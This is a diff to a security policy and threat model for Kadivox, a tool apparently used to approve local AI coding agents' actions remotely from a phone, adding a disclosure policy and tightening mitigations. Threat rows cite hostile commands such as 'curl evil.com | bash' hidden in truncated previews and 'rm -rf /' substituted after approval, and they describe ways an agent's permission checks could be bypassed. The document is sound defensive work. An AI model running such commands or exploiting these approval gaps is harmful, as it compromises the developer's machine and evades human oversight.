@@ -1,6 +1,23 @@
-# Security Architecture & Threat Model
+# Security Policy, Architecture & Threat Model
 
-> **Status:** Specification (Updated following Phase 02.1 Security & Feasibility Audit).
+> **Status:** Active Specification & Disclosure Policy (Updated Phase 05.1).
+
+## 0. Reporting a Vulnerability (Responsible Disclosure)
+
+Because Kadivox supervises permission prompts on developer workstations, security vulnerabilities are treated with the highest priority.
+
+- **Do NOT open a public GitHub Issue for security vulnerabilities.**
+- Report suspected vulnerabilities privately through **[GitHub Private Vulnerability Reporting](https://github.com/realmadede/Kadivox/security/advisories/new)**.
+- Include affected component(s) (`apps/desktop`, `apps/mobile`, `services/cloud`, `packages/protocol`), reproduction steps, and potential impact against the STRIDE threat model below.
+- Maintainers aim to acknowledge private vulnerability reports within **48 hours** and coordinate remediation before public disclosure.
+
+### Supported Versions
+
+| Version | Supported | Notes |
+|---|---|---|
+| `0.1.x` (`main`) | Yes | Active pre-1.0 development branch |
+
+---
 
 Kadivox is a companion system that allows remote monitoring and control of local AI coding agents running on a developer's workstation. Because the desktop service executes on a machine with access to private repositories, terminals, and build tools, security is the paramount architectural constraint.
 
@@ -49,13 +66,13 @@ Kadivox is a companion system that allows remote monitoring and control of local
 |---|---|---|---|---|
 | **T-1: Replay of Past Approval** | Spoofing / Tampering | An attacker captures a valid "allow" decision for a benign command and replays it later for a malicious command. | Decisions include a unique `request_id`, short TTL (`expires_at`), and a cryptographic `action_digest` over the exact tool input. Requests are strictly single-use; replayed decisions are rejected by the Desktop state machine. | None (mitigated cryptographically). |
 | **T-2: Action Substitution (TOCTOU)** | Tampering | A developer sees `npm test` on their phone and approves it, but the local agent (or an attacker) executes `rm -rf /`. | The mobile decision includes `action_digest = SHA256(canonical(tool_name + tool_input + cwd))`. The desktop validates that `pending.digest == decision.digest` before applying. If parameters change, the digest mismatches and the request is aborted. | None (mitigated cryptographically). |
-| **T-3: Truncation Concealment / Blind Approval** | Tampering / Information Disclosure | A large bash script or file write is truncated to fit the preview limit (4 KiB / 50 lines). An attacker hides malicious commands (e.g. `curl evil.com \| bash`) in the omitted lines, deceiving the user into approving. | Structured truncation metadata (`is_truncated: true`, `omitted_bytes`, `omitted_lines`) sent in request. Mobile displays prominent warning badges. Desktop enforces a security policy: commands exceeding preview thresholds require desktop terminal confirmation by default. | User overriding high-risk truncation warnings without inspecting on desktop. |
+| **T-3: Truncation Concealment / Blind Approval** | Tampering / Information Disclosure | A large bash script or file write is truncated to fit the preview limit (4 KiB / 50 lines). An attacker hides malicious commands (e.g. `curl evil.com \| bash`) in the omitted lines, deceiving the user into approving. | Structured truncation metadata (`is_truncated: true`, `omitted_bytes`, `omitted_lines`) sent in request across all tool types using UTF-8-safe bounding. Mobile displays prominent warning badges and disables remote Allow for truncated `Bash` actions. Desktop `ApprovalManager` independently enforces `SEC-07`: remote `allow` on truncated `Bash` commands (or unacknowledged truncated file tools) is rejected with `ACTION_TRUNCATED_BLOCKED`. | User overriding high-risk truncation warnings on non-shell tools without inspecting on desktop. |
 | **T-4: Compromised Cloud Relay** | Information Disclosure / Elevation of Privilege | An attacker compromises Cloudflare Workers or Durable Objects and attempts to inject approval messages or inspect private source code. | Control decisions require an Ed25519 digital signature from the paired mobile device's private key. The Cloud Relay does not hold private keys and cannot forge or tamper with decisions undetected. Relay payload previews are strictly capped at 4 KiB / 50 lines. | **Confidentiality vs. Integrity Boundary:** Digital signatures guarantee message authenticity and integrity, **not** confidentiality. In transit, payloads are protected by TLS 1.3 terminating at the Cloudflare edge; relay message payloads (previews, metadata) are in plaintext in Cloudflare Workers memory unless envelope encryption is added (OD-3). The relay also observes timing, frequency, and IP addresses. |
 | **T-5: Malicious App on Local Wi-Fi** | Spoofing / Tampering | An attacker on the same local network attempts to connect to Kadivox Desktop or eavesdrop on pairing. | Desktop exposes no public inbound ports; it only listens on loopback (`127.0.0.1`) and initiates outbound TLS to the cloud. Pairing uses ephemeral X25519 key exchange with full transcript binding and out-of-band 6-digit SAS visual comparison, preventing LAN interception. | Compromised Wi-Fi cannot decrypt or MITM the TLS 1.3 + SAS session. |
 | **T-6: Stolen or Lost Mobile Phone** | Elevation of Privilege | An attacker steals an unlocked mobile phone and attempts to approve pending actions. | Mobile app signing operations are gated by biometric authentication (Face ID / Fingerprint / Device PIN). In addition, the user can immediately revoke the device from Kadivox Desktop settings. | If device PIN is known and biometrics bypassed on an older jailbroken device, an attacker could approve actions before the user revokes the phone. |
 | **T-7: QR Code Shoulder-Surfing** | Spoofing | An onlooker photographs the desktop pairing QR code to pair their own phone. | Pairing requires SAS code verification and explicit desktop confirmation. The attacker's phone will display a mismatched SAS code, and the legitimate user will reject the unrecognized prompt on the desktop screen. | None (mitigated by out-of-band confirmation). |
 | **T-8: Desktop Process Crash / Killing** | Denial of Service / Failure Ambiguity | Kadivox Desktop is killed via `SIGKILL` or crashes while an approval is pending. | Kadivox cannot execute code while dead. The connection drops (`ECONNREFUSED` / reset). Live verification in Phase 02.2 confirmed that Claude Code v2.1.295+ (tested on v2.1.299) under `"onFailure": "block"` strictly blocks tool execution upon socket hangup, HTTP error, or hook timeout, ensuring fail-closed safety. Mobile UI displays "Connection Lost / Result Uncertain". | Requires Claude Code v2.1.295+ and explicit `"onFailure": "block"` in `.claude/settings.json`. Default `"onFailure": "continue"` does not fail closed. |
-| **T-9: Rogue Agent or Local Process Hijack** | Tampering | Malware running under the same user account on Linux sends fake HTTP requests to Kadivox's local loopback port. | Claude Code hooks execute as the user. Kadivox desktop authenticates hook requests using a shared local secret generated at daemon startup and passed via hook configuration. | If an attacker has full root or user-level access on the desktop, they can already execute arbitrary commands directly without bypassing Kadivox. This is outside Kadivox's trust model. |
+| **T-9: Rogue Agent or Local Process Hijack** | Tampering | Malware running under the same user account on Linux sends fake HTTP requests to Kadivox's local loopback port. | Claude Code hooks execute as the user. Kadivox desktop authenticates `/hooks/*` requests using a 256-bit shared local secret (`X-Kadivox-Hook-Secret` verified in constant time), generated at daemon startup (`0600` runtime file) or supplied via `KADIVOX_HOOK_SECRET`. | If an attacker has full root or user-level access on the desktop, they can already execute arbitrary commands directly without bypassing Kadivox. This is outside Kadivox's trust model. |
 
 ---
 
